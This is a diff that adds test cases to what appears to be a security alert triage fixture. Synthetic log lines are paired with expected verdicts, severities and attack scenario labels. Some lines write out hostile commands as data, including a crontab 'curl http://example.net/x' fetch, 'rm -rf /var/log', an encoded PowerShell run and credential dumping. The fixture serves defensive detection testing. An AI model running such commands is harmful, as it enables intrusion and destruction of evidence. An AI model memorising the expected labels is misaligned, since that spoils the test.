@@ -1677,6 +1677,728 @@
         "severity": "Low",
         "scenarios": []
       }
+    },
+    {
+      "id": "b3-credential-stuffing",
+      "log": [
+        "2026-12-24 10:00:00 IDP credential stuffing suspected 900 attempts from 203.0.113.30 on login page"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "credential-stuffing"
+        ]
+      }
+    },
+    {
+      "id": "b3-web-scan",
+      "log": [
+        "2026-12-24 10:00:00 WAF user-agent=nikto src=203.0.113.31 requests=2400 action=blocked"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "web-scan"
+        ]
+      }
+    },
+    {
+      "id": "b3-ad-recon",
+      "log": [
+        "2026-12-24 10:00:00 PC-21 EDR process=sharphound.exe user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ad-recon"
+        ]
+      }
+    },
+    {
+      "id": "b3-privilege-escalation",
+      "log": [
+        "2026-12-24 10:00:00 PC-21 EDR uac bypass detected user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "privilege-escalation"
+        ]
+      }
+    },
+    {
+      "id": "b3-process-injection",
+      "log": [
+        "2026-12-24 10:00:00 PC-21 EDR createremotethread into explorer.exe by u.exe user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "process-injection"
+        ]
+      }
+    },
+    {
+      "id": "b3-dll-sideloading",
+      "log": [
+        "2026-12-24 10:00:00 PC-22 EDR unsigned dll loaded by signed updater.exe user=nida"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "dll-sideloading"
+        ]
+      }
+    },
+    {
+      "id": "b3-forged-ticket",
+      "log": [
+        "2026-12-24 10:00:00 DC01 NDR golden ticket suspected user=wichai"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "forged-ticket"
+        ]
+      }
+    },
+    {
+      "id": "b3-adcs-abuse",
+      "log": [
+        "2026-12-24 10:00:00 CA01 certificate requested on behalf of administrator by user=wichai"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "adcs-abuse"
+        ]
+      }
+    },
+    {
+      "id": "b3-ntlm-relay",
+      "log": [
+        "2026-12-24 10:00:00 NDR llmnr poisoning from 10.1.7.7"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ntlm-relay"
+        ]
+      }
+    },
+    {
+      "id": "b3-arp-spoofing",
+      "log": [
+        "2026-12-24 10:00:00 SW-CORE1 gateway mac changed for 10.1.7.1 on port 14"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "arp-spoofing"
+        ]
+      }
+    },
+    {
+      "id": "b3-rogue-wifi",
+      "log": [
+        "2026-12-24 10:00:00 WLC evil twin of corporate ssid seen near floor 3"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "rogue-wifi"
+        ]
+      }
+    },
+    {
+      "id": "b3-container-escape",
+      "log": [
+        "2026-12-24 10:00:00 K8S-N2 docker.sock mounted in container web-7"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "container-escape"
+        ]
+      }
+    },
+    {
+      "id": "b3-k8s-abuse",
+      "log": [
+        "2026-12-24 10:00:00 K8S audit clusterrolebinding created cluster-admin for serviceaccount web"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "k8s-abuse"
+        ]
+      }
+    },
+    {
+      "id": "b3-cloud-credentials",
+      "log": [
+        "2026-12-24 10:00:00 CloudTrail instance role web-role used from outside AWS src=198.51.100.60"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "cloud-credentials"
+        ]
+      }
+    },
+    {
+      "id": "b3-cloud-exposure",
+      "log": [
+        "2026-12-24 10:00:00 CSPM bucket hr-files is publicly accessible"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "cloud-exposure"
+        ]
+      }
+    },
+    {
+      "id": "b3-supply-chain",
+      "log": [
+        "2026-12-24 10:00:00 CI malicious package found in lockfile build=812"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "supply-chain"
+        ]
+      }
+    },
+    {
+      "id": "b3-xss",
+      "log": [
+        "2026-12-24 10:00:00 WAF cross-site scripting src=203.0.113.33 uri=/search action=blocked"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "xss"
+        ]
+      }
+    },
+    {
+      "id": "b3-api-abuse",
+      "log": [
+        "2026-12-24 10:00:00 API gateway idor pattern user=client77 read 4100 customer records"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "api-abuse"
+        ]
+      }
+    },
+    {
+      "id": "b3-remote-tool",
+      "log": [
+        "2026-12-24 10:00:00 PC-23 EDR anydesk unapproved install user=malee"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "remote-tool"
+        ]
+      }
+    },
+    {
+      "id": "b3-usb-threat",
+      "log": [
+        "2026-12-24 10:00:00 PC-23 EDR autorun.inf on removable drive user=malee"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "usb-threat"
+        ]
+      }
+    },
+    {
+      "id": "b3-insider-collection",
+      "log": [
+        "2026-12-24 10:00:00 DLP mass download 6200 files user=krit"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "insider-collection"
+        ]
+      }
+    },
+    {
+      "id": "b3-click-to-run",
+      "log": [
+        "2026-12-24 10:00:00 PC-24 EDR runmru powershell command pasted user=pim"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "click-to-run"
+        ]
+      }
+    },
+    {
+      "id": "b3-voice-phishing",
+      "log": [
+        "2026-12-24 10:00:00 HELPDESK caller impersonated finance director and asked for a password reset"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "voice-phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-decoy-touched",
+      "log": [
+        "2026-12-24 10:00:00 DC01 decoy account svc_vault used from 10.1.7.7"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "decoy-touched"
+        ]
+      }
+    },
+    {
+      "id": "b3-ot-command",
+      "log": [
+        "2026-12-24 10:00:00 OT-GW1 modbus unauthorized write to PLC-3 from 10.1.8.4"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "ot-command"
+        ]
+      }
+    },
+    {
+      "id": "b3-exposed-service",
+      "log": [
+        "2026-12-24 10:00:00 SCAN rdp on SRV-OLD1 exposed to internet"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "exposed-service"
+        ]
+      }
+    },
+    {
+      "id": "b3-normal-01",
+      "log": [
+        "2026-12-24 10:00:00 HR user=krit downloaded the leave form"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-02",
+      "log": [
+        "2026-12-24 10:00:00 CI build=813 dependencies installed, no findings"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-03",
+      "log": [
+        "2026-12-24 10:00:00 WLC new approved access point added on floor 3"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-04",
+      "log": [
+        "2026-12-24 10:00:00 SW-CORE1 port 14 up"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-05",
+      "log": [
+        "2026-12-24 10:00:00 K8S-N2 container web-8 started"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-06",
+      "log": [
+        "2026-12-24 10:00:00 CloudTrail role web-role assumed by instance i-1"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-07",
+      "log": [
+        "2026-12-24 10:00:00 CSPM bucket hr-files private, encryption on"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-08",
+      "log": [
+        "2026-12-24 10:00:00 PC-23 anydesk approved by IT ticket 5521 closed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-09",
+      "log": [
+        "2026-12-24 10:00:00 HELPDESK caller verified by call back, password reset done"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-10",
+      "log": [
+        "2026-12-24 10:00:00 OT-GW1 modbus read PLC-3 by historian"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-11",
+      "log": [
+        "2026-12-24 10:00:00 CA01 certificate renewed for web server"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-12",
+      "log": [
+        "2026-12-24 10:00:00 API gateway user=client77 read own profile"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-13",
+      "log": [
+        "2026-12-24 10:00:00 PC-22 signed dll loaded by updater.exe"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-14",
+      "log": [
+        "2026-12-24 10:00:00 SCAN rdp on SRV-OLD1 closed"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-15",
+      "log": [
+        "2026-12-24 10:00:00 LAB red team report meeting at 10:00"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-normal-16",
+      "log": [
+        "2026-12-24 10:00:00 USB keyboard connected PC-24"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Low",
+        "scenarios": []
+      }
+    },
+    {
+      "id": "b3-chain-phish-to-ransom",
+      "log": [
+        "2026-12-24 10:00:00 PC-31 mail phishing link opened user=dao",
+        "2026-12-24 10:01:00 PC-31 powershell.exe -enc SQBFAFgA user=dao",
+        "2026-12-24 10:02:00 PC-31 schtasks /create /tn upd user=dao",
+        "2026-12-24 10:03:00 PC-31 lsass dump by procdump user=dao",
+        "2026-12-24 10:04:00 FS01 4100 files renamed to *.locked user=dao"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "ransomware",
+          "credential-dump",
+          "powershell",
+          "persistence",
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-clickfix-infostealer",
+      "log": [
+        "2026-12-24 10:00:00 PC-32 fake captcha page opened user=fon",
+        "2026-12-24 10:01:00 PC-32 runmru powershell command user=fon",
+        "2026-12-24 10:02:00 PC-32 beacon to 198.51.100.71 every 60s user=fon",
+        "2026-12-24 10:03:00 M365 inbox rule deletemessage created user=fon",
+        "2026-12-24 10:04:00 PROXY user=fon uploaded 4 GB to mega.nz"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "exfiltration",
+          "c2",
+          "mail-forwarding",
+          "click-to-run"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-web-to-host",
+      "log": [
+        "2026-12-24 10:00:00 WEB05 exploit attempt cve-2026-0001 src=198.51.100.72",
+        "2026-12-24 10:01:00 WEB05 process parent=nginx child=/bin/sh",
+        "2026-12-24 10:02:00 WEB05 crontab added curl http://example.net/x",
+        "2026-12-24 10:03:00 WEB05 rm -rf /var/log",
+        "2026-12-24 10:04:00 WEB05 secretsdump output found"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "web-shell",
+          "credential-dump",
+          "web-exploit",
+          "persistence",
+          "log-cleared"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-ad-takeover",
+      "log": [
+        "2026-12-24 10:00:00 PC-33 sharphound.exe user=yut",
+        "2026-12-24 10:01:00 PC-33 uac bypass detected user=yut",
+        "2026-12-24 10:02:00 DC01 as-rep roasting suspected user=yut",
+        "2026-12-24 10:03:00 PC-33 defender real-time protection disabled user=yut",
+        "2026-12-24 10:04:00 DC01 dcsync suspected user=yut"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "dcsync",
+          "defense-disabled",
+          "kerberoasting",
+          "ad-recon",
+          "privilege-escalation"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-cloud",
+      "log": [
+        "2026-12-24 10:00:00 CloudTrail exposed api key used user=ci-bot2 src=198.51.100.73",
+        "2026-12-24 10:01:00 CloudTrail eventName=AttachUserPolicy policy=AdministratorAccess user=ci-bot2",
+        "2026-12-24 10:02:00 CloudTrail eventName=StopLogging user=ci-bot2",
+        "2026-12-24 10:03:00 CloudTrail bucket hr-files now public-read user=ci-bot2"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "defense-disabled",
+          "token-theft",
+          "cloud-exposure",
+          "new-admin"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-insider",
+      "log": [
+        "2026-12-24 10:00:00 PC-34 teamviewer unapproved install user=ton",
+        "2026-12-24 10:01:00 PC-34 usb malware scan alert user=ton",
+        "2026-12-24 10:02:00 DLP bulk download 9000 files user=ton"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "malware",
+          "remote-tool",
+          "usb-threat",
+          "insider-collection"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-container",
+      "log": [
+        "2026-12-24 10:00:00 K8S-N3 malicious npm package ran in container api",
+        "2026-12-24 10:01:00 K8S-N3 docker.sock mounted in container api",
+        "2026-12-24 10:02:00 K8S-N3 xmrig process started"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Critical",
+        "scenarios": [
+          "cryptomining",
+          "container-escape",
+          "supply-chain"
+        ]
+      }
+    },
+    {
+      "id": "b3-chain-vishing",
+      "log": [
+        "2026-12-24 10:00:00 HELPDESK user=mint helpdesk impersonation reported",
+        "2026-12-24 10:01:00 PC-35 rmm not approved installed user=mint",
+        "2026-12-24 10:02:00 PC-35 process hollowing detected user=mint",
+        "2026-12-24 10:03:00 PC-35 pass-the-hash suspected user=mint"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "High",
+        "scenarios": [
+          "lateral-movement",
+          "process-injection",
+          "remote-tool",
+          "voice-phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-notchain-different-users",
+      "log": [
+        "2026-12-24 10:00:00 PC-41 mail phishing reported user=a1",
+        "2026-12-24 10:01:00 PC-42 uac bypass detected user=b2",
+        "2026-12-24 10:02:00 PC-43 schtasks /create /tn backup user=c3"
+      ],
+      "expect": {
+        "verdict": "UNDETERMINED",
+        "severity": "Medium",
+        "scenarios": [
+          "persistence",
+          "privilege-escalation",
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-notchain-all-blocked",
+      "log": [
+        "2026-12-24 10:00:00 PC-44 phishing link user=ek action=blocked",
+        "2026-12-24 10:01:00 PC-44 powershell.exe -enc AAAA user=ek action=blocked",
+        "2026-12-24 10:02:00 PC-44 mimikatz user=ek action=blocked"
+      ],
+      "expect": {
+        "verdict": "TP",
+        "severity": "Low",
+        "scenarios": [
+          "credential-dump",
+          "powershell",
+          "phishing"
+        ]
+      }
+    },
+    {
+      "id": "b3-notchain-authorised",
+      "log": [
+        "2026-12-24 10:00:00 PC-45 sharphound.exe user=rt1",
+        "2026-12-24 10:01:00 PC-45 uac bypass detected user=rt1",
+        "2026-12-24 10:02:00 PC-45 pass-the-hash suspected user=rt1",
+        "Note: authorized penetration test approved by CISO"
+      ],
+      "expect": {
+        "verdict": "BTP",
+        "severity": "Low",
+        "scenarios": [
+          "lateral-movement",
+          "ad-recon",
+          "privilege-escalation"
+        ]
+      }
     }
   ]
 }
